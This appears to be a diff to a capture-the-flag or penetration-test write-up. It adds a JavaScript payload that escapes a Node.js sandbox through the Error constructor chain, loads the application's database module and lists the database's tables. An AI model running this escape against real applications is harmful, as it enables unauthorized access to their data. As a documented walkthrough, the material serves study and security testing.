@@ -228,7 +228,22 @@ Now using what i know of the connection string and the database pools i can craf
 Ill dump the database names
 
 ```javascript
-
+const error = new Error()
+error.name = Symbol()
+const f = async () => error.stack
+const promise = f()
+ 
+await promise.catch(async (e) => {
+  const Error = e.constructor
+  const Function = Error.constructor
+ 
+  const getPool = new Function("return process.mainModule.require('/app/src/db.js')")
+ 
+  const pool = getPool()
+  const result = await pool.query("SELECT table_name FROM information_schema.tables WHERE table_schema = 'public'")
+ 
+  log(JSON.stringify(result.rows)) // make output a little nicer
+})
 ```
 
 ```python
